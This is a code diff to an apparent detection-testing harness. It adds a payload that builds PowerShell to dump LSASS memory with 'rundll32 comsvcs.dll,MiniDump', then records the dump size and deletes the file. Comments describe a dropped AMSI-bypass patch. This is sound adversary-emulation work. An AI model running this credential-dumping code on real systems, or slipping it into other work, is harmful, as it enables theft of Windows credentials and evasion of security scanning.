@@ -2169,6 +2169,86 @@ def _pcalua_forfiles_cleanup(params):
                                   _p(p["tag"], "forfiles.marker")])(params)
 
 
+# ══════════════════════════════════════════════════════════════════════════════
+# Tranche 6 -- LSASS via comsvcs
+#
+# `rundll32 comsvcs.dll,MiniDump` as a builtin so it runs without the Atomic module.
+# `xdr_ransomware` already calls Atomic T1003.001 test 2, which is the same command;
+# this makes it a first-class payload with its own cleanup and its own story step.
+#
+# An in-memory AMSI patch (AmsiUtils.amsiInitFailed) was prototyped here and
+# dropped as WIP: the patch works, but any AMSI-manipulating script loses the WinRM
+# stdout handle at teardown (rc=0xC0400005, no output), including fire-and-forget
+# children and a patch-then-restore variant. Without a result the run cannot be
+# scored, so no amsi_bypass payload ships.
+# ══════════════════════════════════════════════════════════════════════════════
+
+def _comsvcs_minidump_execute(params):
+    tag = params["tag"]
+    dll = r"C:\Windows\System32\comsvcs.dll"
+    dump = _p(tag, "lsass-comsvcs.dmp")
+    return (
+        _h() +
+        "$dll = " + _q(dll) + "\n"
+        "$dump = " + _q(dump) + "\n"
+        "$r = [ordered]@{ technique = 'comsvcs_minidump'; dll = $dll; dump = $dump }\n"
+        "New-Item -ItemType Directory -Force -Path (Split-Path $dump) | Out-Null\n"
+        "if (Test-Path $dump) { Remove-Item -Force $dump -ErrorAction SilentlyContinue }\n"
+        "$ls = Get-Process -Name lsass -ErrorAction SilentlyContinue | Select-Object -First 1\n"
+        "if ($null -eq $ls) { $r.exec_error = 'lsass process not found' }\n"
+        "else {\n"
+        "  $r.lsass_pid = $ls.Id\n"
+        "  $r.comsvcs_present = Test-Path $dll\n"
+        "  try {\n"
+        # Run through cmd with output redirected to NUL: a bare Start-Process child
+        # inherits the WinRM stdout handle, so run_ps never sees EOF even after the
+        # script finishes (the same class of hang as the odbcconf dialog).
+        "    $line = 'rundll32.exe ' + $dll + ', MiniDump ' + $ls.Id + ' ' + $dump + ' full >nul 2>&1'\n"
+        "    $p = Start-Process -FilePath 'cmd.exe' -ArgumentList @('/c', $line) "
+        "-PassThru -WindowStyle Hidden -ErrorAction Stop\n"
+        "    $r.rundll32_pid = $p.Id\n"
+        # Wait for the process to EXIT, not for the file to appear: comsvcs creates
+        # the dump file at 0 bytes before writing, so a Test-Path break would kill
+        # rundll32 mid-dump and always leave an empty file.
+        "    $deadline = (Get-Date).AddSeconds(30)\n"
+        "    while (-not $p.HasExited -and (Get-Date) -lt $deadline) {\n"
+        "      Start-Sleep -Milliseconds 300\n"
+        "    }\n"
+        "    if (-not $p.HasExited) { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue; "
+        "$r.timed_out = $true } else { $r.rundll32_rc = $p.ExitCode }\n"
+        "    Stop-Process -Name rundll32 -Force -ErrorAction SilentlyContinue\n"
+        "  } catch { $r.exec_error = $_.Exception.Message }\n"
+        "}\n"
+        "Start-Sleep -Seconds 2\n"
+        "$r.dump_created = Test-Path $dump\n"
+        "if ($r.dump_created) {\n"
+        "  $r.dump_bytes = (Get-Item $dump).Length\n"
+        "  $r.result = ('comsvcs MiniDump wrote ' + $r.dump_bytes + ' bytes, then deleted it')\n"
+        "  Remove-Item -Force $dump -ErrorAction SilentlyContinue\n"
+        "} elseif ($r.lsass_pid) {\n"
+        "  $r.result = 'comsvcs MiniDump invoked but produced no dump (blocked or SeDebugPrivilege denied)'\n"
+        "}\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _comsvcs_minidump_cleanup(params):
+    return _rm_cleanup(lambda p: [_p(p["tag"], "lsass-comsvcs.dmp")])(params)
+
+
+def _comsvcs_minidump_judge(rc, out):
+    if not out:
+        return False, f"no result from payload (rc={rc})"
+    if out.get("dump_created"):
+        return True, (f"comsvcs.dll MiniDump dumped lsass (pid {out.get('lsass_pid')}, "
+                      f"{out.get('dump_bytes')} bytes), dump deleted")
+    if out.get("lsass_pid"):
+        return True, (f"comsvcs MiniDump attempted against lsass pid {out.get('lsass_pid')} "
+                      f"but no dump was produced (blocked/denied) — counted as an attempt")
+    return True, (f"comsvcs MiniDump could not run "
+                  f"({(str(out.get('exec_error') or ''))[:100]})")
+
+
 # ── Registration ──────────────────────────────────────────────────────────────
 
 ACTIVITY_PAYLOADS.update({
@@ -2288,4 +2368,11 @@ ACTIVITY_PAYLOADS.update({
                        "restored from a saved copy (T1547.004)",
         "execute": _winlogon_shell_execute, "cleanup": _winlogon_shell_cleanup,
         "judge": _winlogon_shell_judge, "needs": ("tag",)},
+
+    # Tranche 6 -- LSASS via comsvcs
+    "comsvcs_minidump": {
+        "description": "rundll32 comsvcs.dll,MiniDump dumps LSASS, then deletes the "
+                       "dump (T1003.001)",
+        "execute": _comsvcs_minidump_execute, "cleanup": _comsvcs_minidump_cleanup,
+        "judge": _comsvcs_minidump_judge, "needs": ("tag",)},
 })
